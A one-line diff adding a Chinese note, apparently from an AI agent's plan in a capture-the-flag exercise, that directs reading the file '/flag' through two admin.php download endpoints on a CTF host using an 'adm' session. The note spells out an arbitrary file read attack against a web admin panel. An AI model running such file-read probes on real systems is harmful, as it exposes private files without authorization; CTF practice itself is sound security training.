@@ -1,0 +1,1 @@
+会话名用 adm；先 confirm_file_read(url=http://node4.anna.nssnode.cn:21824/admin.php?m=ui&f=downloadtheme, param=theme, value=/flag, session=adm)，不行再试 url=http://node4.anna.nssnode.cn:21824/admin.php?m=file&f=download, param=path, value=/flag, session=adm。
